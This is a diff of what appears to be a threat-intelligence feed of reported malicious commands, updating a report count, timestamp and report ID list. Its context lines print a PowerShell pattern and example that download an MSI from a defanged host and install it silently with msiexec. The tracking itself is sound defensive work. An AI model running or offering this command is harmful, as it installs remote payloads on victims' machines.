@@ -785,9 +785,9 @@
   {
     "Pattern": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
     "DistinctPayloadCount": 2,
-    "ReportCount": 33,
+    "ReportCount": 34,
     "FirstSeen": "2026-12-09T17:23:52.232000+00:00",
-    "LastSeen": "2026-12-16T08:29:22.301000+00:00",
+    "LastSeen": "2026-12-16T09:03:27.827000+00:00",
     "ReportIds": [
       "cmxgedjhc03c70omlduo7clid",
       "cmxgw6lxv04400omlz0bn4amt",
@@ -821,7 +821,8 @@
       "cmxpjt33f00ha0oml1flrjur7",
       "cmxpjt85q00io0omli1gg0wks",
       "cmxpk25jv00tg0omlynie99j5",
-      "cmxpvd4u4012b0omlkw28r7tx"
+      "cmxpvd4u4012b0omlkw28r7tx",
+      "cmxpwkz6n01420omllo93ovtx"
     ],
     "PayloadExamples": [
       "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
